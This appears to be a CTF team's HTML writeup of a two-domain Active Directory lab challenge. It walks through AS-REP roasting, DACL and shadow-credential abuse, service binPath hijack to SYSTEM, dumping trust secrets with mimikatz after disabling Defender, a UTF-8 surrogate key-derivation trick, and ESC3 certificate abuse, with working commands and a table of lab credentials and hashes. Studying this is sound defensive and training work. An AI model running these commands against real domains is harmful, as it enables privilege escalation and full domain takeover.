@@ -1,0 +1,433 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8" />
+<meta name="viewport" content="width=device-width, initial-scale=1.0" />
+<title>Old Trusty · platypwnies 2026 writeup · NXT_CTFS</title>
+<meta name="description" content="A legacy-domain DACL, shadow-credential and service chain gives SYSTEM; the one-way trust key only derives correctly on Windows because of lone-surrogate UTF-8 encoding, enabling ESC3 on the core DC." />
+<link rel="icon" href="../images/brand/logo-v2.png" type="image/png" />
+<link rel="stylesheet" href="../css/fonts.css?v=80d02232" />
+<link rel="stylesheet" href="../css/base.css?v=158fffd0" />
+<link rel="stylesheet" href="../css/components.css?v=2f973cf7" />
+<link rel="stylesheet" href="../css/pages.css?v=15906e9c" />
+<script>document.documentElement.classList.add('js');</script>
+</head>
+<body>
+
+<nav class="nav" id="nav">
+  <div class="container nav-inner">
+    <div class="nav-id">
+      <a href="../index.html#top" class="brand">
+        <img src="../images/brand/logo-v2.png" alt="NXT_CTFS logo" />
+        <span class="brand-name">NXT_CTFS</span>
+      </a>
+    </div>
+    <div class="nav-links">
+      <a href="../writeups.html" class="is-active">writeups</a>
+      <a href="../index.html#team">team</a>
+      <a href="../index.html#shell">try a box</a>
+      <a href="../index.html#join">join</a>
+    </div>
+    <div class="nav-cta">
+      <a href="../index.html#join" class="btn btn-secondary">Join us</a>
+      <button class="nav-toggle" id="navToggle" aria-label="Toggle menu" aria-expanded="false">
+        <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round">
+          <line x1="4" y1="7" x2="20" y2="7"></line>
+          <line x1="4" y1="12" x2="20" y2="12"></line>
+          <line x1="4" y1="17" x2="20" y2="17"></line>
+        </svg>
+      </button>
+    </div>
+  </div>
+  <div class="mobile-panel" id="mobilePanel">
+    <a href="../writeups.html">writeups</a>
+    <a href="../index.html#team">team</a>
+    <a href="../index.html#shell">try a box</a>
+    <a href="../index.html#join">join</a>
+  </div>
+</nav>
+
+<div class="wu-progress" aria-hidden="true"><div class="wu-progress-bar" id="wuProgress"></div></div>
+  <main class="page-main container" id="top">
+  <nav class="crumbs" aria-label="Breadcrumb"><a href="../index.html#top">nxt_ctfs</a> <span aria-hidden="true">/</span> <a href="../writeups.html">writeups</a> <span aria-hidden="true">/</span> <a href="../events/platypwnies-2026.html">platypwnies-2026</a> <span aria-hidden="true">/</span> <span>old-trusty</span></nav>
+
+  <header class="page-head">
+    
+    <div class="page-head-body">
+      <h1>Old Trusty <span class="page-sub">two domains, a surrogate-pair trust key</span></h1>
+      <div class="page-meta"><span class="wu-cat wu-cat-ad">AD</span></div>
+      
+      <div class="wu-flagrow">
+        <span class="wu-flagrow-k">flag</span>
+        <code id="wuFlag">PP{d4cl-4cls-sh4d0ws-4nd-s3rv1c3s}</code>
+        <button type="button" class="wu-copy" data-copy="#wuFlag" aria-label="Copy flag">copy</button>
+      </div>
+    </div>
+  </header>
+
+    <div class="wu-layout">
+    <article class="wu-article">
+<blockquote>
+<p><code>PP{d4cl-4cls-sh4d0ws-4nd-s3rv1c3s}</code> (LEGACY DC01)
+<code>PP{trvst-th3-c3rt1f1c4t3-ch41n}</code> (CORE DC02)</p>
+</blockquote>
+<p>Old Trusty was the hardest box we touched at platypwnies and one of the least-solved on the
+scoreboard. It is <strong>two</strong> Active Directory domains joined by a one-way, SID-filtered trust
+(<code>legacy.corp</code> trusts <code>core.corp</code>; <code>trustDirection=2</code> outbound, <code>trustAttributes=4</code> QUARANTINED),
+with RC4 disabled on both DCs so <strong>AES is mandatory</strong>, and a flag on each DC&#39;s Administrator
+Desktop. It cost several sessions, and almost all of that time went into a single byte-level
+key-derivation trap that every off-the-shelf tool gets silently wrong (Flag 2). The long list of
+dead ends at the end is as much the writeup as the kill chain itself.</p>
+<h2 id="summary"><a class="wu-anchor" href="#summary" aria-hidden="true">#</a>Summary</h2>
+<p>Two flags, two very different chains. <strong>Flag 1</strong> is a clean legacy-domain kill chain with no
+guesswork: AS-REP-roast a pre-auth-disabled user, abuse a three-hop DACL chain to write <strong>shadow
+credentials</strong> onto a service account, then hijack a service&#39;s <code>binPath</code> (<code>SERVICE_CHANGE_CONFIG</code>)
+to run as SYSTEM. <strong>Flag 2</strong> is the hard one and the real lesson of the challenge: the one-way
+trust is <em>usable</em>, but only if you can derive the <strong>inter-realm trust account&#39;s AES256 key</strong>. The
+ADC tooling all gets this wrong, because a binary trust password contains <strong>lone UTF-16
+surrogates</strong>, and Windows vs Python encode lone surrogates differently when converting UTF-16LE →
+UTF-8 (Windows substitutes U+FFFD; Python&#39;s <code>surrogatepass</code> emits CESU-8). That single byte-level
+discrepancy changes the PBKDF2 seed and therefore the AES key. Doing the derivation on Windows
+itself (PowerShell/.NET) yields the correct key; with a TGT for <code>core.corp\LEGACY$</code> we enumerate
+CORE, find an enrollment-agent credential on a share, and run a classic <strong>ESC3</strong> certificate abuse
+to PKINIT as <code>core\Administrator</code>.</p>
+<h2 id="solution-exploit"><a class="wu-anchor" href="#solution-exploit" aria-hidden="true">#</a>Solution / Exploit</h2>
+<h3 id="flag-1-legacy-dc01"><a class="wu-anchor" href="#flag-1-legacy-dc01" aria-hidden="true">#</a>FLAG 1 — LEGACY DC01</h3>
+<p><strong>Step 1 — AS-REP roast (no creds).</strong></p>
+<figure class="wu-code" data-lines="2">
+      <figcaption>
+        
+        <span class="wu-code-lang">bash</span>
+        <button type="button" class="wu-copy" data-copy="#code-1" aria-label="Copy code">copy</button>
+      </figcaption>
+      <pre id="code-1"><code class="language-bash"><span class="wu-line" data-line="1"><span class="wu-ln">1</span><span class="wu-lc">GetNPUsers.py legacy.corp/ -dc-ip &lt;target&gt; -usersfile users.txt -no-pass</span></span>
+<span class="wu-line" data-line="2"><span class="wu-ln">2</span><span class="wu-lc"><span class="hljs-comment"># legacy\jdoe : spongebob1        (pre-auth disabled)</span></span></span></code></pre>
+      
+    </figure><p><strong>Step 2 — DACL chain to shadow credentials on <code>svc_ops</code>.</strong> BloodHound/manual enumeration gives:</p>
+<ol>
+<li><code>jdoe</code> has <strong>WriteDacl</strong> on group <strong>&quot;Legacy App Maintainers&quot;</strong></li>
+<li><strong>&quot;Legacy App Maintainers&quot;</strong> has <strong>AddMember</strong> on <strong>&quot;Infrastructure Support&quot;</strong></li>
+<li><strong>&quot;Infrastructure Support&quot;</strong> has <strong>AddKeyCredentialLink</strong> on <strong><code>svc_ops</code></strong></li>
+</ol>
+<figure class="wu-code" data-lines="12">
+      <figcaption>
+        
+        <span class="wu-code-lang">bash</span>
+        <button type="button" class="wu-copy" data-copy="#code-2" aria-label="Copy code">copy</button>
+      </figcaption>
+      <pre id="code-2"><code class="language-bash"><span class="wu-line" data-line="1"><span class="wu-ln">1</span><span class="wu-lc"><span class="hljs-comment"># Grant jdoe WriteMembers on &quot;Legacy App Maintainers&quot;</span></span></span>
+<span class="wu-line" data-line="2"><span class="wu-ln">2</span><span class="wu-lc">dacledit.py -action write -rights WriteMembers -principal jdoe \</span></span>
+<span class="wu-line" data-line="3"><span class="wu-ln">3</span><span class="wu-lc">  -target <span class="hljs-string">&quot;Legacy App Maintainers&quot;</span> -use-ldaps \</span></span>
+<span class="wu-line" data-line="4"><span class="wu-ln">4</span><span class="wu-lc">  -dc-ip &lt;target&gt; legacy.corp/jdoe:spongebob1</span></span>
+<span class="wu-line" data-line="5"><span class="wu-ln">5</span><span class="wu-lc"></span></span>
+<span class="wu-line" data-line="6"><span class="wu-ln">6</span><span class="wu-lc"><span class="hljs-comment"># Walk the membership chain (LDAPS/636 required — LDAP/389 rejects the writes)</span></span></span>
+<span class="wu-line" data-line="7"><span class="wu-ln">7</span><span class="wu-lc">net rpc group addmem <span class="hljs-string">&quot;Legacy App Maintainers&quot;</span> jdoe -U legacy.corp/jdoe%spongebob1 -S &lt;target&gt;</span></span>
+<span class="wu-line" data-line="8"><span class="wu-ln">8</span><span class="wu-lc">net rpc group addmem <span class="hljs-string">&quot;Infrastructure Support&quot;</span> jdoe -U legacy.corp/jdoe%spongebob1 -S &lt;target&gt;</span></span>
+<span class="wu-line" data-line="9"><span class="wu-ln">9</span><span class="wu-lc"></span></span>
+<span class="wu-line" data-line="10"><span class="wu-ln">10</span><span class="wu-lc"><span class="hljs-comment"># Shadow credentials on svc_ops</span></span></span>
+<span class="wu-line" data-line="11"><span class="wu-ln">11</span><span class="wu-lc">certipy shadow auto -u jdoe@legacy.corp -p spongebob1 -account svc_ops -dc-ip &lt;target&gt;</span></span>
+<span class="wu-line" data-line="12"><span class="wu-ln">12</span><span class="wu-lc"><span class="hljs-comment"># -&gt; svc_ops NT hash: 4e631ddaaae8bf1601b67179f3b7ddaa</span></span></span></code></pre>
+      
+    </figure><p><strong>Step 3 — ReportSync service abuse → SYSTEM.</strong> <code>svc_ops</code> holds <strong>SERVICE_CHANGE_CONFIG</strong> on the
+<code>ReportSync</code> service (binPath was <code>cmd.exe /c exit 0</code>, i.e. a no-op &quot;Legacy Report Synchronization
+Agent&quot;). The SCM kills service children after a timeout, so for anything non-trivial we point the
+service at a <strong>scheduled task</strong>:</p>
+<figure class="wu-code" data-lines="5">
+      <figcaption>
+        
+        <span class="wu-code-lang">bash</span>
+        <button type="button" class="wu-copy" data-copy="#code-3" aria-label="Copy code">copy</button>
+      </figcaption>
+      <pre id="code-3"><code class="language-bash"><span class="wu-line" data-line="1"><span class="wu-ln">1</span><span class="wu-lc">services.py -hashes :4e631ddaaae8bf1601b67179f3b7ddaa -dc-ip &lt;target&gt; \</span></span>
+<span class="wu-line" data-line="2"><span class="wu-ln">2</span><span class="wu-lc">  legacy.corp/svc_ops@&lt;target&gt; change -name ReportSync \</span></span>
+<span class="wu-line" data-line="3"><span class="wu-ln">3</span><span class="wu-lc">  -path <span class="hljs-string">&#x27;cmd.exe /c schtasks /create /tn ReadFlag /tr &quot;cmd /c type C:\Users\Administrator\Desktop\flag.txt &gt; C:\challenge\flag_out.txt&quot; /sc once /st 00:00 /ru SYSTEM /f &amp;&amp; schtasks /run /tn ReadFlag&#x27;</span></span></span>
+<span class="wu-line" data-line="4"><span class="wu-ln">4</span><span class="wu-lc"></span></span>
+<span class="wu-line" data-line="5"><span class="wu-ln">5</span><span class="wu-lc">services.py ... start -name ReportSync     <span class="hljs-comment"># returns ERROR_SERVICE_REQUEST_TIMEOUT, but it runs</span></span></span></code></pre>
+      
+    </figure><p>Read <code>C:\challenge\flag_out.txt</code> over SMB → <strong>flag 1</strong>.</p>
+<h3 id="flag-2-core-dc02"><a class="wu-anchor" href="#flag-2-core-dc02" aria-hidden="true">#</a>FLAG 2 — CORE DC02</h3>
+<p><strong>Step 1 — extract the trust secret from DC01.</strong> With SYSTEM on DC01 (from flag 1), first reset
+and then dump the trust material:</p>
+<figure class="wu-code wu-code-output" data-lines="3">
+      <figcaption>
+        
+        <span class="wu-code-lang">output</span>
+        <button type="button" class="wu-copy" data-copy="#code-4" aria-label="Copy code">copy</button>
+      </figcaption>
+      <pre id="code-4"><code class="language-text">nltest /sc_change_pwd:core.corp      # refresh the TDO password
+mimikatz # privilege::debug
+mimikatz # lsadump::trust /patch</code></pre>
+      
+    </figure><p>This returns the trust&#39;s <strong>CLEAR</strong> password blob (240 bytes here) and mimikatz&#39;s derived keys for
+the <code>[Out] CORE.CORP -&gt; LEGACY.CORP</code> direction — that is the shared secret behind the <code>LEGACY$</code>
+trust account on core. (An empty <code>[In]</code> direction is expected: the cross-realm referral path won&#39;t
+work, but <strong>direct authentication as the trust account does</strong>.)</p>
+<p><strong>Step 2 — the AES key-derivation trap.</strong> The trust password is a random binary blob, and
+interpreting it as UTF-16LE produces <strong>lone surrogates</strong> (unpaired code units in U+D800–DFFF).
+Windows derives the AES256 Kerberos key by: UTF-16LE → UTF-8, then PBKDF2-HMAC-SHA1(password,
+salt, 4096), then the RFC 3962 DK step. The catch is the UTF-16LE→UTF-8 step:</p>
+<table>
+<thead>
+<tr>
+<th>Implementation</th>
+<th>Lone surrogate U+D800 becomes</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><strong>Windows (.NET)</strong></td>
+<td>U+FFFD → <code>EF BF BD</code></td>
+</tr>
+<tr>
+<td><strong>Python <code>surrogatepass</code></strong> (impacket, certipy, …)</td>
+<td>CESU-8 → <code>ED A0 80</code></td>
+</tr>
+<tr>
+<td><strong>Python <code>errors=&#39;replace&#39;</code></strong></td>
+<td>U+FFFD → <code>EF BF BD</code> (matches Windows)</td>
+</tr>
+</tbody></table>
+<p>In this challenge&#39;s 240-byte blob, <strong>9 bytes differed</strong> between the two encodings → a <em>completely
+different</em> PBKDF2 seed and therefore a different AES key. On top of that, mimikatz uses a generic
+trust salt, while the KDC advertises <strong><code>CORE.CORPkrbtgtLEGACY</code></strong> for the <code>LEGACY$</code> account (visible
+in PA-ETYPE-INFO2 during AS-REQ). So neither mimikatz&#39;s key (wrong salt) nor any Python derivation
+(wrong UTF-8 encoding) works.</p>
+<p><strong>Step 3 — derive the correct key on Windows.</strong> Upload a PowerShell script to DC01 that does the
+conversion with .NET and derives the key with the KDC&#39;s salt:</p>
+<figure class="wu-code wu-code-output" data-lines="7">
+      <figcaption>
+        
+        <span class="wu-code-lang">powershell</span>
+        <button type="button" class="wu-copy" data-copy="#code-5" aria-label="Copy code">copy</button>
+      </figcaption>
+      <pre id="code-5"><code class="language-powershell">$clear_hex = &quot;65 f6 29 95 ...&quot;          # the CLEAR blob from mimikatz
+$bytes = [byte[]]($clear_hex.Trim() -split '\s+' | % { [Convert]::ToByte($_,16) })
+$password_str = [System.Text.Encoding]::Unicode.GetString($bytes)   # UTF-16LE
+$utf8_bytes   = [System.Text.Encoding]::UTF8.GetBytes($password_str) # lone surrogates -&gt; U+FFFD
+$salt = [System.Text.Encoding]::UTF8.GetBytes(&quot;CORE.CORPkrbtgtLEGACY&quot;)
+$dk = (New-Object System.Security.Cryptography.Rfc2898DeriveBytes($utf8_bytes,$salt,4096)).GetBytes(32)
+&quot;AES256: &quot; + [BitConverter]::ToString($dk).Replace(&quot;-&quot;,&quot;&quot;).ToLower()</code></pre>
+      
+    </figure><figure class="wu-code wu-code-output" data-lines="1">
+      <figcaption>
+        
+        <span class="wu-code-lang">output</span>
+        <button type="button" class="wu-copy" data-copy="#code-6" aria-label="Copy code">copy</button>
+      </figcaption>
+      <pre id="code-6"><code class="language-text">AES256: b6f87dbf1674c4a50785fb13c6912690924aef0d070a9f653ab2cfd36dbc0d88</code></pre>
+      
+    </figure><p><strong>Step 4 — authenticate as <code>LEGACY$</code> to CORE&#39;s KDC.</strong></p>
+<figure class="wu-code" data-lines="3">
+      <figcaption>
+        
+        <span class="wu-code-lang">bash</span>
+        <button type="button" class="wu-copy" data-copy="#code-7" aria-label="Copy code">copy</button>
+      </figcaption>
+      <pre id="code-7"><code class="language-bash"><span class="wu-line" data-line="1"><span class="wu-ln">1</span><span class="wu-lc">getTGT.py -aesKey b6f87dbf1674c4a50785fb13c6912690924aef0d070a9f653ab2cfd36dbc0d88 \</span></span>
+<span class="wu-line" data-line="2"><span class="wu-ln">2</span><span class="wu-lc">  -dc-ip &lt;target&gt; core.corp/LEGACY\$</span></span>
+<span class="wu-line" data-line="3"><span class="wu-ln">3</span><span class="wu-lc"><span class="hljs-comment"># TGT for LEGACY$@CORE.CORP obtained</span></span></span></code></pre>
+      
+    </figure><p><strong>Step 5 — enumerate CORE through the trust account.</strong> Get a service ticket and browse SMB:</p>
+<figure class="wu-code" data-lines="4">
+      <figcaption>
+        
+        <span class="wu-code-lang">bash</span>
+        <button type="button" class="wu-copy" data-copy="#code-8" aria-label="Copy code">copy</button>
+      </figcaption>
+      <pre id="code-8"><code class="language-bash"><span class="wu-line" data-line="1"><span class="wu-ln">1</span><span class="wu-lc">KRB5CCNAME=./LEGACY\$.ccache getST.py -k -no-pass \</span></span>
+<span class="wu-line" data-line="2"><span class="wu-ln">2</span><span class="wu-lc">  -spn cifs/DC02.core.corp -dc-ip &lt;target&gt; core.corp/LEGACY\$</span></span>
+<span class="wu-line" data-line="3"><span class="wu-ln">3</span><span class="wu-lc"></span></span>
+<span class="wu-line" data-line="4"><span class="wu-ln">4</span><span class="wu-lc">KRB5CCNAME=<span class="hljs-string">&#x27;./LEGACY$@cifs_DC02.core.corp@CORE.CORP.ccache&#x27;</span> smbclient.py -k -no-pass DC02.core.corp</span></span></code></pre>
+      
+    </figure><p>The <code>Software$</code> share contains <code>PKI/LegacyClient/enrollment-agent.xml</code>, holding credentials for
+<code>svc_enrollment@core.corp</code>:</p>
+<figure class="wu-code wu-code-output" data-lines="1">
+      <figcaption>
+        
+        <span class="wu-code-lang">output</span>
+        <button type="button" class="wu-copy" data-copy="#code-9" aria-label="Copy code">copy</button>
+      </figcaption>
+      <pre id="code-9"><code class="language-text">svc_enrollment : oUqaAUD/Te3RSlK2F/Eo5KRAAx1enUPE/qKwxhriK864PlM6aA1!</code></pre>
+      
+    </figure><p><strong>Step 6 — ESC3 (enrollment-agent certificate abuse).</strong></p>
+<figure class="wu-code" data-lines="2">
+      <figcaption>
+        
+        <span class="wu-code-lang">bash</span>
+        <button type="button" class="wu-copy" data-copy="#code-10" aria-label="Copy code">copy</button>
+      </figcaption>
+      <pre id="code-10"><code class="language-bash"><span class="wu-line" data-line="1"><span class="wu-ln">1</span><span class="wu-lc">certipy find -u svc_enrollment@core.corp \</span></span>
+<span class="wu-line" data-line="2"><span class="wu-ln">2</span><span class="wu-lc">  -p <span class="hljs-string">&#x27;oUqaAUD/Te3RSlK2F/Eo5KRAAx1enUPE/qKwxhriK864PlM6aA1!&#x27;</span> -dc-ip &lt;target&gt; -target &lt;target&gt;</span></span></code></pre>
+      
+    </figure><p><code>svc_enrollment</code> (via the <code>PKI Automation</code> group) can enroll the <strong><code>EnrollmentAgent</code></strong> template
+(EKU <em>Certificate Request Agent</em>), and the <strong><code>User</code></strong> template accepts enrollment agents with <strong>no
+principal restriction</strong> — textbook ESC3:</p>
+<figure class="wu-code" data-lines="11">
+      <figcaption>
+        
+        <span class="wu-code-lang">bash</span>
+        <button type="button" class="wu-copy" data-copy="#code-11" aria-label="Copy code">copy</button>
+      </figcaption>
+      <pre id="code-11"><code class="language-bash"><span class="wu-line" data-line="1"><span class="wu-ln">1</span><span class="wu-lc"><span class="hljs-comment"># 1) get an enrollment-agent certificate</span></span></span>
+<span class="wu-line" data-line="2"><span class="wu-ln">2</span><span class="wu-lc">certipy req -u svc_enrollment@core.corp \</span></span>
+<span class="wu-line" data-line="3"><span class="wu-ln">3</span><span class="wu-lc">  -p <span class="hljs-string">&#x27;oUqaAUD/Te3RSlK2F/Eo5KRAAx1enUPE/qKwxhriK864PlM6aA1!&#x27;</span> \</span></span>
+<span class="wu-line" data-line="4"><span class="wu-ln">4</span><span class="wu-lc">  -ca CORE-CORE-DC02-CA -template EnrollmentAgent -target &lt;target&gt; -dc-ip &lt;target&gt;</span></span>
+<span class="wu-line" data-line="5"><span class="wu-ln">5</span><span class="wu-lc"></span></span>
+<span class="wu-line" data-line="6"><span class="wu-ln">6</span><span class="wu-lc"><span class="hljs-comment"># 2) use it to request a cert on behalf of Administrator</span></span></span>
+<span class="wu-line" data-line="7"><span class="wu-ln">7</span><span class="wu-lc">certipy req -u svc_enrollment@core.corp \</span></span>
+<span class="wu-line" data-line="8"><span class="wu-ln">8</span><span class="wu-lc">  -p <span class="hljs-string">&#x27;oUqaAUD/Te3RSlK2F/Eo5KRAAx1enUPE/qKwxhriK864PlM6aA1!&#x27;</span> \</span></span>
+<span class="wu-line" data-line="9"><span class="wu-ln">9</span><span class="wu-lc">  -ca CORE-CORE-DC02-CA -template User -on-behalf-of <span class="hljs-string">&#x27;core\Administrator&#x27;</span> \</span></span>
+<span class="wu-line" data-line="10"><span class="wu-ln">10</span><span class="wu-lc">  -pfx svc_enrollment.pfx -target &lt;target&gt; -dc-ip &lt;target&gt;</span></span>
+<span class="wu-line" data-line="11"><span class="wu-ln">11</span><span class="wu-lc"><span class="hljs-comment"># -&gt; administrator.pfx</span></span></span></code></pre>
+      
+    </figure><p><strong>Step 7 — PKINIT as Administrator, then read the flag.</strong></p>
+<figure class="wu-code" data-lines="5">
+      <figcaption>
+        
+        <span class="wu-code-lang">bash</span>
+        <button type="button" class="wu-copy" data-copy="#code-12" aria-label="Copy code">copy</button>
+      </figcaption>
+      <pre id="code-12"><code class="language-bash"><span class="wu-line" data-line="1"><span class="wu-ln">1</span><span class="wu-lc">certipy auth -pfx administrator.pfx -dc-ip &lt;target&gt;</span></span>
+<span class="wu-line" data-line="2"><span class="wu-ln">2</span><span class="wu-lc"><span class="hljs-comment"># core\Administrator NT hash: 6a1d63f952ad27b6bf764616d0460283  (TGT -&gt; administrator.ccache)</span></span></span>
+<span class="wu-line" data-line="3"><span class="wu-ln">3</span><span class="wu-lc"></span></span>
+<span class="wu-line" data-line="4"><span class="wu-ln">4</span><span class="wu-lc">KRB5CCNAME=./administrator.ccache smbclient.py -k -no-pass DC02.core.corp</span></span>
+<span class="wu-line" data-line="5"><span class="wu-ln">5</span><span class="wu-lc"><span class="hljs-comment"># use C$ ; get Users\Administrator\Desktop\flag.txt</span></span></span></code></pre>
+      
+    </figure><h2 id="flags"><a class="wu-anchor" href="#flags" aria-hidden="true">#</a>Flag(s)</h2>
+<figure class="wu-code wu-code-output" data-lines="2">
+      <figcaption>
+        
+        <span class="wu-code-lang">output</span>
+        <button type="button" class="wu-copy" data-copy="#code-13" aria-label="Copy code">copy</button>
+      </figcaption>
+      <pre id="code-13"><code class="language-text">PP{d4cl-4cls-sh4d0ws-4nd-s3rv1c3s}     # flag 1 — LEGACY DC01 \Users\Administrator\Desktop\flag.txt
+PP{trvst-th3-c3rt1f1c4t3-ch41n}        # flag 2 — CORE DC02   \Users\Administrator\Desktop\flag.txt</code></pre>
+      
+    </figure><h2 id="notes-pitfalls"><a class="wu-anchor" href="#notes-pitfalls" aria-hidden="true">#</a>Notes / Pitfalls</h2>
+<p>This box cost several sessions. The dead ends are the writeup.</p>
+<ul>
+<li><strong>Defender eats mimikatz.</strong> On a <em>fresh</em> instance, Defender is ON and deletes <code>mimikatz.exe</code> on
+landing. Disable real-time protection (and/or add an exclusion) and re-upload.</li>
+<li><strong><code>services.py start</code> always &quot;fails&quot;.</strong> It returns <code>ERROR_SERVICE_REQUEST_TIMEOUT</code> even when the
+payload executed as SYSTEM. Don&#39;t chase the error — verify side effects (the output file).</li>
+<li><strong>&quot;The trust is misprovisioned / half-built&quot; was WRONG.</strong> An important intermediate conclusion
+(Sessions 5–6) was that CORE had no accepting trust for LEGACY and the trust was one-way/broken —
+backed by real evidence: legacy&#39;s TDO <code>trustAuthOutgoing</code> empty, <code>getST krbtgt/CORE.CORP</code> →
+<code>KDC_ERR_S_PRINCIPAL_UNKNOWN</code>, CORE rejecting every forged inter-realm ticket
+(<code>KRB_AP_ERR_BAD_INTEGRITY</code> for AES, <code>ETYPE_NOSUPP</code> for RC4), and a <strong>129-salt-convention brute</strong>
+× {impacket KDF, raw PBKDF2} × {raw, u16, hex, latin1, truncated, reversed, base64,
+surrogatepass…} producing <strong>zero</strong> hits. The lesson: the brute looked exhaustive but was
+systematically wrong in the one dimension nobody varied — <em>the UTF-16LE→UTF-8 conversion of lone
+surrogates</em>.</li>
+<li><strong>The cross-realm referral is genuinely dead here</strong> — don&#39;t waste time on <code>getST krbtgt/CORE.CORP</code>
+or forged inter-realm tickets. The working path is a <strong>direct AS-REQ as the trust account</strong>
+(<code>core.corp\LEGACY$</code>) with a correctly-derived AES key; NTLM is rejected for trust accounts
+(<code>STATUS_NOLOGON_INTERDOMAIN_TRUST_ACCOUNT</code>), and RC4 is off on both DCs, so <strong>an AES key is
+mandatory</strong>.</li>
+<li><strong>Salt must be the KDC&#39;s, not mimikatz&#39;s.</strong> <code>CORE.CORPkrbtgtLEGACY</code> (as advertised in
+PA-ETYPE-INFO2), <em>not</em> a generic <code>LEGACY.CORPkrbtgt</code>-style salt.</li>
+<li><strong>Coercion was a dead end.</strong> EFSRPC not listening even on a null session, PrinterBug
+<code>ept_s_not_registered</code> (spooler off), DFSNM needs an authenticated core session we didn&#39;t have.
+CORE exposes only the standard DC port set (no HTTP/web-enrolment; no WinRM/RDP).</li>
+<li><strong>CORE does not trust LEGACY-CA.</strong> A cert forged with the legacy CA key for <code>administrator@core.corp</code>
+(or <code>legacy@core.corp</code>) → PKINIT → <code>KDC_ERROR_CLIENT_NOT_TRUSTED</code>. The bridge into core is the
+<strong>trust account + core&#39;s own CA</strong>, not the legacy CA.</li>
+<li><strong>DNS was a red herring.</strong> legacy&#39;s <code>core.corp</code> zone was an AD-integrated secondary with 0
+records (DC01 couldn&#39;t resolve <code>dc02.core.corp</code> or <code>_kerberos._tcp.core.corp</code>); we added A/SRV
+records as DA and it still didn&#39;t change the Kerberos outcome.</li>
+<li><strong>Provisioning details (for archaeology).</strong> The bootstrap script <code>common.ps1</code> on the role disk
+describes <code>Ensure-ChallengeCA</code> (LEGACY-CA on DC01), <code>Set-PeerConditionalForwarder</code>,
+<code>Install-ChallengeFlag</code>, and <code>Rotate-DomainAdministratorPassword</code> (a random
+<code>base64(36B)+&quot;aA1!&quot;</code>). Its <code>BootstrapPassword = &quot;Packer-Build-Only-2026!&quot;</code> is build-only and is
+<strong>not</strong> valid on a live box (the Administrator password is rotated at provisioning). The
+trust-creation role scripts were deleted after provisioning, so their text is not recoverable.</li>
+</ul>
+<h2 id="credentials-collected"><a class="wu-anchor" href="#credentials-collected" aria-hidden="true">#</a>Credentials collected</h2>
+<table>
+<thead>
+<tr>
+<th>Account</th>
+<th>Domain</th>
+<th>Credential</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><code>jdoe</code></td>
+<td>legacy.corp</td>
+<td><code>spongebob1</code> / NT <code>54bd2b0484dae7de17cce2f837597b76</code></td>
+</tr>
+<tr>
+<td><code>svc_ops</code></td>
+<td>legacy.corp</td>
+<td>NT <code>4e631ddaaae8bf1601b67179f3b7ddaa</code></td>
+</tr>
+<tr>
+<td><code>Administrator</code></td>
+<td>legacy.corp</td>
+<td>NT <code>9142e1c061faa6bc1092f213dc15af38</code></td>
+</tr>
+<tr>
+<td><code>krbtgt</code></td>
+<td>legacy.corp</td>
+<td>NT <code>09a414480b16a946027edad9c9d260c9</code></td>
+</tr>
+<tr>
+<td>Trust (<code>LEGACY$</code> on core)</td>
+<td>core.corp</td>
+<td>AES256 <code>b6f87dbf1674c4a50785fb13c6912690924aef0d070a9f653ab2cfd36dbc0d88</code></td>
+</tr>
+<tr>
+<td><code>svc_enrollment</code></td>
+<td>core.corp</td>
+<td><code>oUqaAUD/Te3RSlK2F/Eo5KRAAx1enUPE/qKwxhriK864PlM6aA1!</code></td>
+</tr>
+<tr>
+<td><code>Administrator</code></td>
+<td>core.corp</td>
+<td>NT <code>6a1d63f952ad27b6bf764616d0460283</code></td>
+</tr>
+</tbody></table>
+<h2 id="domain-sids"><a class="wu-anchor" href="#domain-sids" aria-hidden="true">#</a>Domain SIDs</h2>
+<ul>
+<li>LEGACY: <code>S-1-5-21-472651491-2478382064-1031694744</code></li>
+<li>CORE:   <code>S-1-5-21-2429661416-260090189-2427659033</code></li>
+</ul>
+
+    </article>
+    <nav class="wu-toc" aria-label="On this page">
+        <button type="button" class="wu-toc-toggle" aria-expanded="false">On this page</button>
+        <p class="wu-toc-h">On this page</p>
+        <ol><li><a href="#summary">Summary</a></li><li><a href="#solution-exploit">Solution / Exploit</a><ol class="wu-toc-sub"><li><a href="#flag-1-legacy-dc01">FLAG 1 — LEGACY DC01</a></li><li><a href="#flag-2-core-dc02">FLAG 2 — CORE DC02</a></li></ol></li><li><a href="#flags">Flag(s)</a></li><li><a href="#notes-pitfalls">Notes / Pitfalls</a></li><li><a href="#credentials-collected">Credentials collected</a></li><li><a href="#domain-sids">Domain SIDs</a></li></ol>
+      </nav>
+  </div>
+
+  <nav class="wu-pager" aria-label="More writeups">
+    <a class="wu-pager-link wu-pager-prev" href="matryoshka.html"><span class="wu-pager-dir">&larr; Previous</span><span class="wu-pager-name">Matryoshka</span></a>
+    <a class="wu-pager-link wu-pager-next" href="platylocker.html"><span class="wu-pager-dir">Next &rarr;</span><span class="wu-pager-name">PlatyLocker</span></a>
+  </nav>
+</main>
+
+<footer class="footer container">
+  <div class="footer-grid">
+    <div>
+      <a href="../index.html#top" class="footer-brand">
+        <img src="../images/brand/logo-v2.png" alt="NXT_CTFS logo" />
+        <span>NXT_CTFS</span>
+      </a>
+      <p class="footer-tag">A team built around curiosity, persistence, and the occasional 3am breakthrough.</p>
+    </div>
+    <div class="footer-col">
+      <h4>Connect</h4>
+      <a href="https://discord.gg/AnmfSNMvS" target="_blank" rel="noopener noreferrer">Discord</a>
+      <a href="https://github.com/HappyCPPD/NxT-s-Team-Library" target="_blank" rel="noopener noreferrer">GitHub</a>
+      <a href="https://ctftime.org/team/442864" target="_blank" rel="noopener noreferrer">CTFtime</a>
+    </div>
+  </div>
+  <div class="footer-bottom">
+    <span>&copy; 2026 NXT_CTFS. All rights reserved.</span>
+    <span class="footer-hint">Two flags on this page. One is in the sandbox.</span>
+  </div>
+</footer>
+
+<script src="../js/script.js?v=f4895203"></script>
+</body>
+</html>
